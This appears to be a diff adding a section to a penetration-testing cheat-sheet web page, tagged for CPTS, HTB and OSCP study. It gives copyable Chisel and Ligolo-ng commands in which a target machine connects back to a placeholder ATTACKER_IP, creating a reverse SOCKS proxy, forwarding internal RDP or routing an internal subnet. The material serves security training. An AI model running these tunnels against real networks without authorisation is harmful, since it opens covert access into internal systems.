@@ -1,0 +1,51 @@
+<section class="tool-section" id="chisel" data-category="Misc">
+  <div class="section-header">
+    <div class="section-icon">🔀</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Pivoting & Tunneling</div>
+      <h1 class="section-title">Chisel & Ligolo-ng</h1>
+      <div class="section-desc">TCP/UDP tunneling tools for pivoting through internal networks. Essential for reaching otherwise inaccessible segments.</div>
+      <div class="section-badges"><span class="badge badge-cpts">CPTS</span><span class="badge badge-htb">HTB</span><span class="badge badge-oscp">OSCP</span></div>
+    </div>
+  </div>
+  <div class="subsection"><div class="subsection-title">Chisel</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="# Attacker:\nchisel server -p 8080 --reverse\n\n# Target (reverse SOCKS):\nchisel client ATTACKER_IP:8080 R:socks" data-desc="Chisel reverse SOCKS proxy">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ Reverse SOCKS Proxy</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'# Attacker:\nchisel server -p 8080 --reverse\n\n# Target (reverse SOCKS):\nchisel client ATTACKER_IP:8080 R:socks')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code"># Attacker:
+chisel server -p 8080 --reverse
+
+# Target (pivot machine):
+chisel client ATTACKER_IP:8080 R:socks</div><div class="cmd-desc">Creates SOCKS5 proxy on attacker port 1080. Add <code>socks5 127.0.0.1 1080</code> to <code>/etc/proxychains.conf</code>, then prefix commands with <code>proxychains</code>.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="# Attacker:\nchisel server -p 8080 --reverse\n\n# Target (forward specific port):\nchisel client ATTACKER_IP:8080 R:3389:192.168.1.10:3389" data-desc="Chisel forward specific remote port">
+        <div class="cmd-card-header"><span class="cmd-label">Forward Specific Port</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'# Attacker:\nchisel server -p 8080 --reverse\n\n# Target:\nchisel client ATTACKER_IP:8080 R:3389:192.168.1.10:3389')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code"># Attacker:
+chisel server -p 8080 --reverse
+
+# Target:
+chisel client ATTACKER_IP:8080 R:3389:192.168.1.10:3389
+# Now RDP via: xfreerdp /v:127.0.0.1:3389</div><div class="cmd-desc">Forward internal RDP to attacker localhost. Pattern: <code>R:LOCAL_PORT:INTERNAL_IP:INTERNAL_PORT</code>. Use for any specific service access.</div></div>
+      </div>
+    </div>
+  </div>
+  <div class="subsection"><div class="subsection-title">Ligolo-ng (Advanced Pivoting)</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="# Attacker (proxy):\nsudo ligolo-ng proxy --selfcert -laddr 0.0.0.0:11601\n\n# Target (agent):\nligolo-ng agent -connect ATTACKER_IP:11601 -ignore-cert\n\n# In Ligolo UI:\nsession -> start\nsudo ip route add 192.168.1.0/24 dev ligolo" data-desc="Ligolo-ng complete setup">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ Ligolo-ng Full Setup</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'# Attacker (proxy):\nsudo ligolo-ng proxy --selfcert -laddr 0.0.0.0:11601\n\n# Target (agent):\nligolo-ng agent -connect ATTACKER_IP:11601 -ignore-cert\n\n# In Ligolo UI:\nsession -> start\nsudo ip route add 192.168.1.0/24 dev ligolo')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code"># Attacker (proxy server):
+sudo ligolo-ng proxy --selfcert -laddr 0.0.0.0:11601
+
+# Target (agent):
+ligolo-ng agent -connect ATTACKER_IP:11601 -ignore-cert
+
+# In Ligolo proxy UI:
+session    # Select session
+start      # Start tunneling
+
+# Add route on attacker:
+sudo ip route add 192.168.1.0/24 dev ligolo</div><div class="cmd-desc">Ligolo-ng creates a TUN interface — tools work natively without proxychains! Route the internal subnet through the interface. Far better performance than Chisel for multi-hop pivoting.</div></div>
+      </div>
+    </div>
+  </div>
+</section>
